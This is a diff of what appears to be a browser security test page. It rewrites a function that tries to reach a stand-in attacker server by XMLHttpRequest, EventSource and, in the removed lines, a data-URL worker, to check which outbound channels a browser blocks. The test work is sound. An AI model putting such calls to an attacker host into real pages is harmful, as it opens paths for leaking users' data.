@@ -84,10 +84,11 @@ const imageOutcome = async (): Promise<string> =>
   });
 
 /**
- * Opens a socket to the attacker, starts a worker and loads a script of
- * the attacker's. A browser that refuses one may say so or say nothing,
- * so none is waited for: the attacker's server says what got out, and the
- * page what ran.
+ * Opens a socket, a request and an event stream to the attacker, and loads
+ * a script of the attacker's. A browser that refuses one may say so or say
+ * nothing, so none is waited for: the attacker's server says what got out,
+ * and the page what ran. (What a worker reaches: the workers page in
+ * attack-apps.ts.)
  */
 const startUnanswered = (): void => {
   try {
@@ -99,9 +100,19 @@ const startUnanswered = (): void => {
     // Refused outright.
   }
   try {
-    const worker = new Worker(\`data:text/javascript,fetch("\${attacker}/worker");postMessage(1)\`);
-    worker.addEventListener("message", () => {
-      document.body.dataset.worker = "ran";
+    const request = new XMLHttpRequest();
+    request.addEventListener("load", () => {
+      document.body.dataset.request = "ran";
+    });
+    request.open("GET", \`\${attacker}/request\`);
+    request.send();
+  } catch {
+    // Refused outright.
+  }
+  try {
+    const events = new EventSource(\`\${attacker}/events\`);
+    events.addEventListener("open", () => {
+      document.body.dataset.events = "ran";
     });
   } catch {
     // Refused outright.
